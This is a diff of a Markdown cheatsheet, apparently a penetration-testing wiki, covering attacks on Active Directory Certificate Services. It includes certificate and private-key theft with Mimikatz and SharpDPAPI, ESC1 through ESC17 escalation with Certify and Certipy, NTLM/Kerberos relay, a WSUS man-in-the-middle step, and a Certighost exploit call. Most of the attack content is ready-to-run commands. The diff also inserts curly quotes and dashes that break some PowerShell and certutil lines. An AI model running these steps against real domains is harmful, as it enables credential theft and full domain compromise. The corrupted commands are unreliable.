@@ -26,7 +26,7 @@ Find the **Cert Publishers** group :
 * From UNIX-like systems: `rpc net group members "Cert Publishers" -U "DOMAIN"/"User"%"Password" -S "DomainController"`
 * From Windows systems: `net group "Cert Publishers" /domain`
 
-Find the PKI and enumerate the templates and configurations from Linux:
+Find the PKI and enumerate the templates and configurations from Linux:&#x20;
 
 ```bash
 netexec ldap 'domaincontroller' -d 'contoso' -u 'user' -p 'password' -M adcs
@@ -36,7 +36,7 @@ certipy find -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP'
 Find the CA from Windows:
 
 ```powershell
-certutil -config - -ping
+certutil –config – -ping
 Certify.exe cas
 Certify.exe find
 ```
@@ -47,11 +47,11 @@ Enumerate the HTTP ports on the servers, enumerate the shares to find **CertEnro
 
 ### Export user certificates with Crypto APIs - THEFT1
 
-With a session on a machine as a user, it is possible to export his certificate from the Windows Certificate Manager. With an interactive session and if **the private keys are exportable** :
+With a session on a machine as a user, it is possible to export his certificate from the Windows Certificate Manager. With an interactive session and if **the private keys are exportabl**:
 
 `certmgr.msc -> All Tasks → Export...` to export a password protected .pfx file.
 
-With PowerShell :
+With PowerShell:
 
 ```powershell
 $mypwd = ConvertTo-SecureString -String "Password123!" -Force -AsPlainText
@@ -65,7 +65,7 @@ CertStealer.exe --list
 CertStealer.exe --export pfx <CERT_THUMBPRINT>
 ```
 
-If the CAPI or CNG APIs are configured to block the private key export, they can be patched with Mimikatz :
+If the CAPI or CNG APIs are configured to block the private key export, they can be patched with Mimikatz:
 
 ```batch
 mimikatz # 
@@ -80,7 +80,7 @@ crypto::certificates /export
 
 #### User certificates
 
-With the master key :
+With the master key:
 
 ```powershell
 #With SharpDPAPI
@@ -113,7 +113,7 @@ openssl rsa -inform PVK -outform PEM -in dpapi_private_key.pvk -out private.pem
 openssl pkcs12 -in public.pem -inkey private.pem -password pass:bar -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out cert.pfx
 ```
 
-With a domain backup key to first decrypt all possible master keys :
+With a domain backup key to first decrypt all possible master keys:
 
 ```powershell
 SharpDPAPI.exe certificates /pvk:key.pvk
@@ -121,13 +121,13 @@ SharpDPAPI.exe certificates /pvk:key.pvk
 
 #### Machine certificates
 
-Same, but in a elevated context :
+Same, but in a elevated context:
 
 ```powershell
 SharpDPAPI.exe certificates /machine
 ```
 
-To convert a PEM file to a PFX :
+To convert a PEM file to a PFX:
 
 ```bash
 openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out cert.pfx
@@ -135,7 +135,7 @@ openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provid
 
 ### Finding certificate files - THEFT4
 
-To search for possibly certificate and key related files with Seatbelt :
+To search for possibly certificate and key related files with Seatbelt:
 
 ```powershell
 ./Seatbelt.exe "dir C:\ 10 \.(pfx|pem|p12)`$ false"
@@ -149,11 +149,11 @@ Other interesting extensions :
 * .`csr` : Certificate signing request file. This does not contain certificates or keys
 * `.jks/.keystore/.keys` : Java Keystore. May contain certs + private keys used by Java applications
 
-To find what the certificate can do :
+To find what the certificate can do:
 
 ```powershell
-$CertPath = ".\cert.pfx"
-$CertPass = "Password123!"
+$CertPath = “.\cert.pfx”
+$CertPass = “Password123!”
 $Cert = New-Object System.Security.Cryptography.X509Certificates.X509Certificate2 @($CertPath, $CertPass)
 $Cert.EnhancedKeyUsageList
 
@@ -161,7 +161,7 @@ $Cert.EnhancedKeyUsageList
 certutil.exe -dump -v cert.pfx
 ```
 
-Verify if a found certificate is the CA certificate (you are really lucky) :
+Verify if a found certificate is the CA certificate (you are really lucky):
 
 ```powershell
 #Show certificate thumbprint
@@ -241,11 +241,13 @@ _The attacker, however, can renew the certificate before expiration. This can fu
 
 ## Domain Privesc
 
-### Template Attacks - ESC1, 2, 3, 9, 10, 13, 14, 15
+{% hint style="info" %}
+In case PKINIT authentication fails with "Object SID mismatch between certificate and user", this means that Strong Certificate Mapping has been enabled. To avoid this error, you have to specify the target user SID in the `req` command, with `-sid 'SID'`with Certipy, and `/sid 'SID'` with Certify.
+{% endhint %}
 
-**In case PKINIT authentication fails with "Object SID mismatch between certificate and user", this means that Strong Certificate Mapping has been enabled. To avoid this error, you have to specify the target user SID in the `req` command, with `-sid 'SID'`with Certipy, and `/sid 'SID'` with Certify.**
+### Template Attacks - ESC1, 2, 3, 9, 10, 13, 14, 15, 17
 
-[![image-1640805125672.png](/uploads/images/gallery/2021-12/scaled-1680-/mlK5E1SH1D1CzLOG-image-1640805125672.png)](/uploads/images/gallery/2021-12/mlK5E1SH1D1CzLOG-image-1640805125672.png)
+![](<.gitbook/assets/image (1).png>)
 
 * **ESC1** : SAN authorized & Low Privileged Users can enroll & Authentication EKU
 * **ESC2** : Low Privileged Users can enroll & Any or No EKU
@@ -253,11 +255,11 @@ _The attacker, however, can renew the certificate before expiration. This can fu
   * A template allows a low-privileged user to use an enrollment agent certificate.
   * Another template allows a low privileged user to use the enrollment agent certificate to request a certificate on behalf of another user, and the template defines an EKU that allows for domain authentication.
 
-#### Template misconfiguration - ESC1, 2 & 3
+#### Template misconfiguration - ESC1, 2, 3 & 17
 
-##### Windows
+\##### Windows
 
-###### ESC1 & 2
+{% code title="ESC1 & 2" %}
 ```powershell
 # Find vulnerable/abusable certificate templates using default low-privileged group
 Certify.exe find /vulnerable
@@ -271,10 +273,11 @@ Certify.exe request /ca:CA.contoso.local\CA /template:"Vulnerable template" /alt
 # Convert PEM to PFX (from Linux)
 openssl pkcs12 -in cert.pem -keyex -CSP "Microsoft Enhanced Cryptographic Provider v1.0" -export -out admin.pfx
 ```
+{% endcode %}
 
 If **ANY EKU** but no Client Authentication, it can be used as en **ESC3**.
 
-###### ESC2 & 3
+{% code title="ESC2 & ESC3" %}
 ```powershell
 # Request an enrollment agent certificate
 Certify.exe request /ca:CA.contoso.local\CA /template:Vuln-EnrollAgentTemplate
@@ -282,10 +285,11 @@ Certify.exe request /ca:CA.contoso.local\CA /template:Vuln-EnrollAgentTemplate
 # Request a certificate on behalf of another to a template that allow for domain authentication
 Certify.exe request /ca:CA.contoso.local\CA /template:User /onbehalfon:CONTOSO\Admin /enrollcert:enrollmentAgentCert.pfx /enrollcertpw:Passw0rd!
 ```
+{% endcode %}
 
-##### Linux
+\##### Linux
 
-###### ESC1 & 2
+{% code title="ESC1 & 2" %}
 ```bash
 # enumerate and save text, json and bloodhound (original) outputs
 certipy find -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -old-bloodhound
@@ -299,16 +303,32 @@ certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_hos
 #To specify a computer account in the SAN
 certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_host' -ca 'ca_name' -template 'vulnerable template' -dns 'dc.contoso.local'
 ```
+{% endcode %}
 
 If **ANY EKU** but no Client Authentication, it can be used as en **ESC3**.
 
-###### ESC2 & 3
+{% code title="ESC2 & 3" %}
 ```bash
 # Request a certificate specifying the Certificate Request Agent EKU
 certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_host' -ca 'ca_name' -template 'vulnerable template'
 
 # Used issued certificate to request another certificate on behalf of another user
 certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_host' -ca 'ca_name' -template 'User' -on-behalf-of 'contoso\domain admin' -pfx 'user.pfx'
+```
+{% endcode %}
+
+ESC17 resembles ESC1 but targets templates that permit server authentication. A low-privileged requester can specify an arbitrary identity in the certificate's SAN, potentially impersonating a server such as WSUS. Exploitation depends on the domain-specific conditions below.
+
+```bash
+# Request a certificate vulnerable to ESC17
+certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_host' -ca 'ca_name' -template 'vulnerable template' -dns <WSUS_FQDN>
+```
+
+The resulting certificate can support a _man-in-the-middle_ attack against a WSUS server that requires HTTPS.
+
+```bash
+openssl pkcs12 -in <WSUS_HOSTNAME>.pfx -out <WSUS_HOSTNAME>.pem -nodes --passin pass:
+sudo wsuks -t <target_IP> --WSUS-Server <WSUS_FQDN> --tls-cert <WSUS_HOSTNAME>.pem
 ```
 
 #### Extension misconfiguration - ESC9 & 10
@@ -326,9 +346,9 @@ certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_hos
     * A template that specifiy client authentication is enabled
     * `GenericWrite` right against any account A to compromise any account B without a UPN already set (machine accounts or buit-in Administrator account for example)
 
-##### Windows
+\##### Windows
 
-###### ESC9
+* ESC9
 
 Here, **user1** has `GenericWrite` against **user2** and want to compromise **user3**. **user2** is allowed to enroll in a vulnerable template that specifies the `CT_FLAG_NO_SECURITY_EXTENSION` flag in the `msPKI-Enrollment-Flag` value.
 
@@ -345,7 +365,7 @@ Set-DomainObject user2 -Set @{'userPrincipalName'='user2@contoso.local'} -Verbos
 Rubeus.exe asktgt /getcredentials /certificate:"BASE64_CERTIFICATE" /password:"CERTIFICATE_PASSWORD" /domain:"contoso.local" /dc:"DOMAIN_CONTROLLER" /show
 ```
 
-###### ESC10 - Case 1
+* ESC10 - Case 1
 
 Here, **user1** has `GenericWrite` against **user2** and want to compromise **user3**.
 
@@ -362,7 +382,7 @@ Set-DomainObject user2 -Set @{'userPrincipalName'='user2@contoso.local'} -Verbos
 Rubeus.exe asktgt /getcredentials /certificate:"BASE64_CERTIFICATE" /password:"CERTIFICATE_PASSWORD" /domain:"contoso.local" /dc:"DOMAIN_CONTROLLER" /show
 ```
 
-###### ESC10 - Case 2
+* ESC10 - Case 2
 
 Here, **user1** has `GenericWrite` against **user2** and want to compromise the domain controller **DC$@contoso.local**.
 
@@ -379,9 +399,9 @@ Set-DomainObject user2 -Set @{'userPrincipalName'='user2@contoso.local'} -Verbos
 
 Now, authentication with the obtained certificate will be performed through Schannel. It can be used to perform, for example, an RBCD.
 
-##### Linux
+\##### Linux
 
-###### ESC9
+* ESC9
 
 Here, **user1** has `GenericWrite` against **user2** and want to compromise **user3**. **user2** is allowed to enroll in a vulnerable template that specifies the `CT_FLAG_NO_SECURITY_EXTENSION` flag in the `msPKI-Enrollment-Flag` value.
 
@@ -398,7 +418,7 @@ certipy account update -username 'user1@contoso.local' -p 'password' -user user2
 certipy auth -pfx 'user3.pfx' -domain 'contoso.local'
 ```
 
-###### ESC10 - Case 1
+* ESC10 - Case 1
 
 Here, **user1** has `GenericWrite` against **user2** and want to compromise **user3**.
 
@@ -415,7 +435,7 @@ certipy account update -username 'user1@contoso.local' -p 'password' -user user2
 certipy auth -pfx 'user3.pfx' -domain 'contoso.local'
 ```
 
-###### ESC10 - Case 2
+* ESC10 - Case 2
 
 Here, **user1** has `GenericWrite` against **user2** and want to compromise the domain controller **DC$@contoso.local**.
 
@@ -436,9 +456,9 @@ certipy auth -pfx dc.pfx -dc-ip 'DC_IP' -ldap-shell
 
 Issuance policy can be added to certificate template in the `msPKI-Certificate-Policy` attribute. Issuing policies are `msPKI-Enterprise-Oid` objects found in the PKI OID container (`CN=OID,CN=Public Key Services,CN=Services`, in the Configuration Naming Context).
 
-This object has an `msDS-OIDToGroupLink` attribute which allows a policy to be linked to an AD group so that a system can authorise a user presenting the certificate as if he were a member of this group. As explained by[ Jonas Bülow Knudsen](https://twitter.com/Jonas\_B\_K) [here](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53).
+This object has an `msDS-OIDToGroupLink` attribute which allows a policy to be linked to an AD group so that a system can authorise a user presenting the certificate as if he were a member of this group. As explained by[ Jonas Bülow Knudsen](https://twitter.com/Jonas_B_K) [here](https://posts.specterops.io/adcs-esc13-abuse-technique-fda4272fbd53).
 
-##### Windows
+\##### Windows
 
 Identify a template with an issuance policy.
 
@@ -458,9 +478,9 @@ Then just request a certificate from the template.
 .\Certify.exe request /ca:CA.contoso.local\CA01 /template:"Vulnerable template"
 ```
 
-##### Linux
+\##### Linux
 
-This [PR](https://github.com/ly4k/Certipy/pull/196) on Certipy permits to identify template with issuance policy, and which ones are linked to group.
+This [PR ](https://github.com/ly4k/Certipy/pull/196)on Certipy permits to identify template with issuance policy, and which ones are linked to group.
 
 ```bash
 certipy find -u 'user1@contoso.local' -p 'password' -dc-ip 'DC_IP'
@@ -476,7 +496,7 @@ certipy req -u 'user1@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_ho
 
 Theory and requirements for this privilege escalation technique are pretty complex, and it is mandatory to have strong knowledges about certificate mapping. I recommend you to read [this page](https://www.thehacker.recipes/ad/movement/ad-cs/certificate-templates#certificate-mapping) first.
 
-##### Detection
+\##### Detection
 
 * Check for sufficient rights against `altSecurityIdentities` attributes:
 
@@ -498,7 +518,7 @@ dacledit.py -action 'read' -principal 'controlled_object' -target 'target_object
 Get-AltSecIDMapping -SearchBase "CN=Users,DC=contoso,DC=local"
 ```
 
-##### ESC14 A - Write access on altSecurityIdentities
+\##### ESC14 A - Write access on altSecurityIdentities
 
 * The attacker has write access to the `altSecurityIdentities` attribute of the **target**
 * He can enrol on a certificate as the **victim** and create an explicit mapping for the **target** by modifying its `altSecurityIdentities` attribute and pointing it to the obtained certificate
@@ -518,7 +538,7 @@ Get-AltSecIDMapping -DistinguishedName $TARGET_DN
 # Use the previous certificate to authenticate as the target
 ```
 
-##### ESC14 B - Target with X509RFC822 (email)
+\##### ESC14 B - Target with X509RFC822 (email)
 
 * The **target** has an explicit weak mapping of type `X509RFC822`
 * The attacker can modify the `mail` attribute of the **victim** so that it matches the `X509RFC822` mapping of the **target**
@@ -530,7 +550,7 @@ Get-AltSecIDMapping -DistinguishedName $TARGET_DN
 * For PKINIT, `StrongCertificateBindingEnforcement` is set to `0` or `1`
 * For Schannel, `CertificateMappingMethods` indicates `0x8` and `StrongCertificateBindingEnforcement` is set to `0` or `1`
 
-```powershell
+```bash
 # Overwrite the mail attribute of the victim to match the X509RFC822 mapping of the target
 $victim = [ADSI]"LDAP://$VICTIM_DN"
 $victim.Properties["mail"].Value = $TARGET_EMAIL
@@ -540,7 +560,7 @@ $victim.CommitChanges()
 Certify.exe request /ca:contoso\ca /template:$TEMPLATE_MAIL
 ```
 
-##### ESC14 C - Target with X509IssuerSubject
+\##### ESC14 C - Target with X509IssuerSubject
 
 * The **target** has an explicit weak mapping of type `X509IssuerSubject`
 * The attacker can modify the `cn` or `dNSHostName` attribute of the **victim** to match the subject of the `X509IssuerSubject` mapping of the **target**
@@ -567,7 +587,7 @@ Get-ADUser $VICTIM
 Certify.exe request /ca:contoso\ca /template:$TEMPLATE
 ```
 
-##### ESC14 D - Target with X509SubjectOnly
+\##### ESC14 D - Target with X509SubjectOnly
 
 * The **target** has an explicit weak mapping of type `X509SubjectOnly`
 * The attacker can modify the `cn` or `dNSHostName` attribute of the **victim** to match the subject of the `X509SubjectOnly` mapping of the **target**
@@ -593,7 +613,7 @@ $victim.CommitChanges()
 Certify.exe request /ca:contoso\ca /template:$TEMPLATE /machine
 ```
 
-#### Arbitrary application policy - ESC15 (CVE-2024-49019)
+#### Arbitrary application policy - ESC15 (CVE-2024-49019) <a href="#esc15-cve-2024-49019-arbitrary-application-policy" id="esc15-cve-2024-49019-arbitrary-application-policy"></a>
 
 * [https://www.thehacker.recipes/ad/movement/adcs/certificate-templates#esc15-cve-2024-49019-arbitrary-application-policy](https://www.thehacker.recipes/ad/movement/adcs/certificate-templates#esc15-cve-2024-49019-arbitrary-application-policy)
 
@@ -612,7 +632,7 @@ certipy auth -pfx administrator.pfx -dc-ip 'DC_IP'
 
 #### Sufficient rights against a template - ESC4
 
-* [https://github.com/daem0nc0re/Abusing\_Weak\_ACL\_on\_Certificate\_Templates](https://github.com/daem0nc0re/Abusing\_Weak\_ACL\_on\_Certificate\_Templates)
+* [https://github.com/daem0nc0re/Abusing\_Weak\_ACL\_on\_Certificate\_Templates](https://github.com/daem0nc0re/Abusing_Weak_ACL_on_Certificate_Templates)
 * [https://http418infosec.com/ad-cs-the-certified-pre-owned-attacks#esc4](https://http418infosec.com/ad-cs-the-certified-pre-owned-attacks#esc4)
 
 1. Get Enrollment rights for the vulnerable template
@@ -627,7 +647,7 @@ certipy auth -pfx administrator.pfx -dc-ip 'DC_IP'
    * No EKU
 6. Request a high privileged certificate for authentication and perform Pass-The-Ticket attack
 
-##### Windows
+\##### Windows
 
 ```powershell
 # Add Certificate-Enrollment rights
@@ -646,9 +666,9 @@ Set-DomainObject -SearchBase "CN=Certificate Templates,CN=Public Key Services,CN
 Set-DomainObject -SearchBase "CN=Certificate Templates,CN=Public Key Services,CN=Services,CN=Configuration,DC=contoso,DC=local" -Identity templateName -Set @{'mspki-certificate-application-policy'='1.3.6.1.5.5.7.3.2'} -Verbose
 ```
 
-##### Linux
+\##### Linux
 
-* Quick override and restore
+{% code title="Quick override and restore" %}
 ```bash
 # Overwrite the certificate template and save the old configuration
 certipy template -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -template templateName -save-old
@@ -656,8 +676,9 @@ certipy template -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -template 
 # After the ESC1 attack, restore the original configuration
 certipy template -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -template templateName -configuration 'templateName.json'
 ```
+{% endcode %}
 
-* Precise modification
+{% code title="Precise modification" %}
 ```bash
 # Query a certificate template (all attributes)
 python3 modifyCertTemplate.py -template templateName contoso.local/user:pass
@@ -681,6 +702,7 @@ python3 modifyCertTemplate.py -template templateName -add enrollee_supplies_subj
 # Editting Certificate Application Policy Extension
 python3 modifyCertTemplate.py -template templateName -value "'1.3.6.1.5.5.7.3.2', '1.3.6.1.5.2.3.4'" -property mspki-certificate-application-policy contoso.local/user:pass 
 ```
+{% endcode %}
 
 #### Sufficient rights against several objects - ESC5
 
@@ -707,9 +729,9 @@ So the privesc from DA in a child domain to EA in the root domain is quit straig
 
 #### Sufficient rights against the CA - ESC7
 
-* [https://ppn.snovvcrash.rocks/pentest/infrastructure/ad/ad-cs-abuse#vulnerable-ca-aces-esc7](https://ppn.snovvcrash.rocks/pentest/infrastructure/ad/ad-cs-abuse#vulnerable-ca-aces-esc7)
+[https://ppn.snovvcrash.rocks/pentest/infrastructure/ad/ad-cs-abuse#vulnerable-ca-aces-esc7](https://ppn.snovvcrash.rocks/pentest/infrastructure/ad/ad-cs-abuse#vulnerable-ca-aces-esc7)
 
-##### Windows
+\##### Windows
 
 * _If an attacker gains control over a principal that has the **ManageCA** right over the CA, he can remotely flip the `EDITF_ATTRIBUTESUBJECTALTNAME2` bit to allow SAN specification in any template_
 
@@ -760,7 +782,7 @@ PSPKI > Get-CertificationAuthority -ComputerName CA.contoso.local | Get-PendingR
 Certify.exe download /ca:CA.contoso.local\CA01 /id:1337
 ```
 
-##### Linux
+\##### Linux
 
 When it is not possible to restart the `CertSvc` service to enable the `EDITF_ATTRIBUTESUBJECTALTNAME2 attribute`,the built-in template **SubCA** can be usefull.
 
@@ -793,11 +815,11 @@ certipy req -u 'user@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_hos
 
 ### CA Configuration - ESC6, 12, 16
 
-#### EDITF_ATTRIBUTESUBJECTALTNAME2 - ESC6
+#### **EDITF\_ATTRIBUTESUBJECTALTNAME2 - ESC6**
 
 If the CA flag **EDITF\_ATTRIBUTESUBJECTALTNAME2** is set, it is possible to specify a SAN in any certificate request. This ESC has been patched with the Certifried CVE patch. If the updates are installed, exploitation requires either a template vulnerable to ESC9 or misconfigured registry keys vulnerable to ESC10.
 
-##### Windows
+\##### Windows
 
 ```powershell
 # Find info about CA
@@ -808,10 +830,10 @@ Certify.exe /enrolleeSuppliesSubject
 Certify.exe /clientauth
 
 # Request certif with SAN
-Certify.exe request /ca:'domain\ca' /template:"Certificate template" /altname:"admin"
+Certify.exe request /ca:CA.contoso.local\CA /template:"Certificate template" /altname:"admin"
 ```
 
-##### Linux
+\##### Linux
 
 ```bash
 # Verify if the flag is set
@@ -832,7 +854,7 @@ This is a USB device connected to the CA server via a USB port, or a USB device 
 
 With an access to the PKI server, it is possible to either redirect the the YubiHSM connection to a controlled machine, or import the PKI certificate and retrieve its private key to forge arbitrary certificate. Everything is explained [here](https://www.thehacker.recipes/a-d/movement/ad-cs/certificate-authority#shell-access-to-adcs-ca-with-yubihsm-esc12).
 
-#### Security Extension Disabled on CA - ESC16
+#### **Security Extension Disabled on CA -** ESC16
 
 > When a CA has the OID `1.3.6.1.4.1.311.25.2` added to its `policy\DisableExtensionList` registry setting (under `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\<CA-Name>\PolicyModules\<PolicyModuleName>`), every certificate issued by this CA will lack this SID security extension. This effectively makes _all_ templates published by this CA behave as if they were individually configured with the `CT_FLAG_NO_SECURITY_EXTENSION` flag (as seen in ESC9).
 >
@@ -840,7 +862,7 @@ With an access to the PKI server, it is possible to either redirect the the Yubi
 
 To be exploitable, the DC must also not being configured to run in Full Enforcement Mode (`StrongCertificateBindingEnforcement` registry key value is `not` 2). View the previous link in the quote for more details.
 
-The exploitation can be performed in the exact same way as an [ESC9](/books/cheatsheets-82c/page/active-directory-certificate-services#bkmrk-extension-misconfigu), but for any template enabled on the PKI.
+The exploitation can be performed in the exact same way as an [ESC9](ad-cs.md#extension-misconfiguration-esc9-and-10), but for any template enabled on the PKI.
 
 ```bash
 # Check target UPN
@@ -879,7 +901,7 @@ certipy auth -pfx 'administrator.pfx' -dc-ip 'DC_IP'
 
 If the HTTP endpoint is up on the CA and it accept NTLM authentication, it is vulnerable to NTLM or Kerberos relay.
 
-##### NTLM Relay
+\##### NTLM Relay
 
 ```bash
 # Prepare relay
@@ -907,7 +929,7 @@ sudo socat TCP-LISTEN:8530,fork TCP:80
 ntlmrelayx -t "http://CA/certsrv/certfnsh.asp" --adcs --template "Computer"
 ```
 
-##### Kerberos Relay
+\##### Kerberos Relay
 
 It is possible with the last versions of **mitm6** and **krbrelayx**.
 
@@ -938,8 +960,10 @@ The CVE is well explained [here](https://www.thehacker.recipes/ad/movement/ad-cs
 ```powershell
 #Clean the SPNs on the controlled computer account
 Set-ADComputer <controlled_name> -ServicePrincipalName @{}
+
 #Set the dNSHostName value to the name of a computer account to impersonate
 Set-ADComputer <controlled_name> -DnsHostName dc.contoso.local
+
 #Request a certificate
 Certify.exe request /ca:CA.contoso.local\CA /template:"Machine"
 ```
@@ -957,6 +981,14 @@ bloodyAD.py -u user1 -p password -d contoso.local setAttribute 'CN=<controlled_n
 
 #Request a certificate
 certipy req -u '<controlled_name>@contoso.local' -p 'password' -dc-ip 'DC_IP' -target 'ca_host' -ca 'ca_name' -template 'Machine'
+```
+
+### Certighost (CVE-2026-54121)
+
+The [Certighost technical analysis](https://gist.github.com/H0j3n/a5ef2609b5f2944ac2390a191a534c26) describes a secondary directory lookup, called a _chase_, that the CA can perform during enrollment in environments with multiple domain controllers in different domains.
+
+```bash
+python3 certighost.py -d <domain> -u user -p password --dc-ip <DC_IP>
 ```
 
 ## Domain Persistence
